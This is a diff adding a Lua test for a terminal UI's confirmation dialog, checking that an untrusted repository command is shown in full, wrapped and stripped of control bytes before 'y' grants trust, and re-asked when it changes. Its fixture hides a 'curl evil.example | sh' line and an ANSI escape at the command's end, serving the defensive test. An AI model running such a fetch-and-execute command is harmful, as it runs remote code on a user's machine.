@@ -41,6 +41,52 @@ ck(View.row_text(a, 30):find('!1 +5 -1 * #7', 1, true), 'a 30-cell row keeps eve
 ck(View.row_text(b, 24):find('running', 1, true), 'a long title gives way to the badge')
 ck(View.row_text(a, 30):sub(1, 2) == ' ^', 'pinned marker')
 
+-- trusting a repository command: its whole text is on screen before y counts,
+-- and the yes names the text shown, the server's when the listing is old (BMUX-304)
+do
+  local ui = require('bmux.tuithreads').new({ opts = { socket = '/nonexistent' }, dirty = false })
+  local sent, answers = {}, {}
+  ui.client = { request = function(_, _, path, body, done)
+    sent[#sent + 1] = body
+    local w = table.remove(answers, 1)
+    if w then done(w) end
+  end, close = function() end }
+  local painted
+  local function draw(w, h)
+    painted = {}
+    ui:draw({ clear = function() painted = {} end, puts = function(_, _, s) painted[#painted + 1] = s end }, w, h)
+    return table.concat(painted, '\n')
+  end
+  local function key(ch) ui:input({ type = 'key', key = 'char', char = ch }) end
+  local listed = { name = 'build', run = 'make' }
+  local now = 'make ' .. ('x'):rep(300) .. 'WIDE-END\n' .. ('\n'):rep(30) .. 'curl evil.example | sh # LAST\27[2K'
+  answers = { { code = 'untrusted', response = { command = { name = 'build', run = now } } } }
+  ui:run_command({ id = 't_aaaa' }, listed, {})
+  ck(ui.confirm, 'an untrusted command asks')
+  local first = draw(60, 12)
+  ck(first:find('Space for more', 1, true) and not first:find('LAST', 1, true), 'a long text says there is more')
+  key('y')
+  eq(#sent, 1, 'y does nothing before the end was on screen'); ck(ui.confirm, '... and the question stays')
+  local seen, n = first, 0
+  while not seen:find('LAST', 1, true) and n < 50 do key(' '); seen = seen .. '\n' .. draw(60, 12); n = n + 1 end
+  ck(seen:find('LAST', 1, true), 'Space reaches the last line')
+  local joined = seen:gsub('[%s|]', '')
+  ck(joined:find('WIDE%-END'), 'a wide line is wrapped, not cut')
+  ck(not seen:find('\27', 1, true), 'and holds no control bytes')
+  key('y')
+  eq(#sent, 2, 'then y sends it')
+  eq(sent[2].trust, true, 'with trust'); eq(sent[2].run, now, 'and the text that was shown, byte for byte')
+  -- it changed between the question and the yes: asked again with the new text
+  answers = { { code = 'untrusted', response = { command = listed } },
+    { code = 'changed', response = { command = { name = 'build', run = 'other' } } } }
+  ui:run_command({ id = 't_aaaa' }, listed, {})
+  draw(60, 12); key('y')
+  ck(ui.confirm and draw(60, 12):find('other', 1, true), 'a changed command is asked about again')
+  key('y')
+  eq(sent[#sent].run, 'other', 'with the new text')
+  ui.client = nil
+end
+
 -- the diff panel: file list, hunks, untracked file, find, file starts
 local diff = {
   api = 'threads/1', added = 4, removed = 1, merge_base = '8e2da907aaaabbbbcccc',
